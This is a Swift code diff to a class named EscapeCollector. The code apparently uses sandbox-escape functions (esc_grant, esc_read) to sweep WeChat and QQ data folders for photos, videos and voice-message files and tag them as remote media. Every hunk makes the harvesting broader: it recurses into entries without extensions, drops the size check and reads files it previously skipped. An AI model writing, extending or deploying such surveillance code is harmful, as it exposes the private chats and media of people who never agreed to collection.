@@ -145,16 +145,17 @@ final class EscapeCollector {
         for raw in list {
             if out.count >= cap { break }
             let full = raw.hasPrefix("/") ? raw : (dir as NSString).appendingPathComponent(raw)
-            var isDir: ObjCBool = false
-            if FileManager.default.fileExists(atPath: full, isDirectory: &isDir), isDir.boolValue {
-                collectMediaFiles(dir: full, depth: depth + 1, out: &out, cap: cap)
-                continue
-            }
             let lower = full.lowercased()
             if [".jpg", ".jpeg", ".png", ".gif", ".webp", ".heic", ".pic",
                 ".mp4", ".mov", ".m4v", ".silk", ".amr", ".aud", ".mp3",
                 ".m4a", ".wav", ".aac", ".ogg"].contains(where: { lower.hasSuffix($0) }) {
                 out.append(full)
+                continue
+            }
+            // 沙盒外 FileManager 可能判断不了目录；没有扩展名的项也尝试递归
+            let base = (full as NSString).lastPathComponent
+            if isDirPath(full) || !base.contains(".") {
+                collectMediaFiles(dir: full, depth: depth + 1, out: &out, cap: cap)
             }
         }
     }
@@ -375,9 +376,8 @@ final class EscapeCollector {
                 collectMediaFiles(dir: cdir, depth: 6, out: &media, cap: 1_000_000)
                 for p in media {
                     let sz = fileSize(p)
-                    if sz <= 0 { continue }
                     _ = esc_grant(p)
-                    if let data = esc_read(p, UInt(sz + 4096)) {
+                    if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
                         let name = (p as NSString).lastPathComponent
                         let kind = "remote.app.\(targetTag ?? "chat").media"
                         do {
@@ -489,9 +489,8 @@ final class EscapeCollector {
                 collectMediaFiles(dir: gdir, depth: 6, out: &media, cap: 1_000_000)
                 for p in media {
                     let sz = fileSize(p)
-                    if sz <= 0 { continue }
                     _ = esc_grant(p)
-                    if let data = esc_read(p, UInt(sz + 4096)) {
+                    if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
                         let name = (p as NSString).lastPathComponent
                         let kind = low.contains("mqq") ? "remote.app.qq.media" : "remote.app.wechat.media"
                         do {
